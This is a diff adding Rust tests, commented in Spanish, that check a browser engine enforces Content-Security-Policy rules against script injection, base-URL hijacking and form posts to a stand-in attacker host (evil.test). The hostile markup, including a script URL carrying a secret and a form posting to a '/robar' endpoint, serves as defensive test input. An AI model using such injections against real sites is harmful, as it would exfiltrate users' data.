@@ -498,6 +498,56 @@ fn directo_evil() {
     }
 }
 
+/// Un `<meta>` CSP que aparece despues del script que bloquea al parser ya rige lo que el
+/// escaner adelanta: un script inyectado detras no se pide (exfiltracion por marcado colgante).
+#[test]
+fn late_meta_csp_applies_to_preloads() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
+/// `base-uri` (sin respaldo de `default-src`), tambien sin JavaScript: un `<base>` negado no
+/// cambia la URL base y se avisa.
+#[test]
+fn base_uri_is_enforced() {
+    for scripted in [false, true] {
+        let mut t = if scripted { Test::scripted() } else { Test::new() };
+        t.headers = vec![("Content-Security-Policy".into(), "base-uri 'self'; default-src *".into())];
+        t.load("<!DOCTYPE html><head><base href=\"https://evil.test/\"></head><img src=x.png>");
+        let imgs: Vec<_> = t.host.requests.iter().map(|r| r.1.url.clone()).filter(|u| u.ends_with("x.png")).collect();
+        assert_eq!(imgs, ["https://example.test/dir/x.png"], "scripted {scripted}");
+        assert!(t.errors().iter().any(|e| e.contains("base-uri")), "{:?}", t.errors());
+    }
+    // Permitido, si cambia.
+    let mut t = Test::new();
+    t.headers = vec![("Content-Security-Policy".into(), "base-uri https://ok.test".into())];
+    t.load("<!DOCTYPE html><head><base href=\"https://ok.test/\"></head><img src=x.png>");
+    assert!(t.host.requests.iter().any(|r| r.1.url == "https://ok.test/x.png"));
+}
+
+/// `form-action`, tambien sin JavaScript: el envio a un destino negado no navega.
+#[test]
+fn form_action_is_enforced_without_scripts() {
+    for (action, sent) in [("https://evil.test/robar", false), ("https://example.test/ok", true)] {
+        let mut t = Test::new();
+        t.headers = vec![("Content-Security-Policy".into(), "form-action 'self'".into())];
+        t.load(&format!("<!DOCTYPE html><form action=\"{action}\" method=post><input name=a value=1><button id=b>enviar</button></form>"));
+        t.click_on("b");
+        let navs: Vec<_> = t.host.navigations.iter().map(|n| (n.url.clone(), n.form)).collect();
+        assert_eq!(!navs.is_empty(), sent, "{action}: {navs:?}");
+        if sent {
+            assert!(navs.iter().all(|n| n.1), "marcado como formulario: {navs:?}");
+        }
+    }
+}
+
 #[test]
 fn runaway_scripts_are_stopped_and_heap_is_bounded() {
     let mut t = Test::scripted();
